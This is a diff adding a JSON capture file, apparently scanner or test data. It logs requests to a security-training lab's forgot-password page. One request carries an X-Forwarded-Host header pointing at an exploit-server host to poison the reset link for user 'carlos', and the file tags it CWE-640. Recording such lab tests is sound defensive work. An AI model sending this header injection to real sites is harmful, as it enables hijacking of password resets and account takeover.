@@ -1,0 +1,109 @@
+{
+ "key": "reset-poisoning-middleware",
+ "family": "password_reset",
+ "captured_at": "2026-12-14T21:16:10+0700",
+ "ca": [
+  {
+   "id": "yeu_cau_kem_x_forwarded_host",
+   "loai": "tx",
+   "mong_doi": [
+    "Password reset poisoning via host header (unverified)",
+    "Password reset link built from attacker-controlled host"
+   ],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "POST",
+      "url": "https://0a4e00ec044d27c385366dab006900a8.web-security-academy.net/forgot-password",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "X-Forwarded-Host": "exploit-0a8000a0043327ab85fe6cd1018200f4.exploit-server.net",
+       "Cookie": "session=[che]",
+       "Content-Length": "15",
+       "Content-Type": "application/x-www-form-urlencoded",
+       "Host": "0a4e00ec044d27c385366dab006900a8.web-security-academy.net"
+      },
+      "body": "username=carlos"
+     },
+     "response": {
+      "status_code": 200,
+      "length": 2967,
+      "location": null
+     }
+    }
+   ],
+   "findings": [
+    {
+     "weakness": "Password reset poisoning via host header (unverified)",
+     "cwe": "CWE-640",
+     "severity": "medium",
+     "confidence": 0.5
+    }
+   ]
+  },
+  {
+   "id": "yeu_cau_dat_lai",
+   "loai": "tx",
+   "mong_doi": [],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "POST",
+      "url": "https://0a4e00ec044d27c385366dab006900a8.web-security-academy.net/forgot-password",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Content-Length": "15",
+       "Content-Type": "application/x-www-form-urlencoded",
+       "Host": "0a4e00ec044d27c385366dab006900a8.web-security-academy.net"
+      },
+      "body": "username=wiener"
+     },
+     "response": {
+      "status_code": 200,
+      "length": 2967,
+      "location": null
+     }
+    }
+   ],
+   "findings": []
+  },
+  {
+   "id": "form_quen_mat_khau",
+   "loai": "tx",
+   "mong_doi": [],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "GET",
+      "url": "https://0a4e00ec044d27c385366dab006900a8.web-security-academy.net/forgot-password",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Host": "0a4e00ec044d27c385366dab006900a8.web-security-academy.net"
+      },
+      "body": null
+     },
+     "response": {
+      "status_code": 200,
+      "length": 3209,
+      "location": null
+     }
+    }
+   ],
+   "findings": []
+  }
+ ]
+}
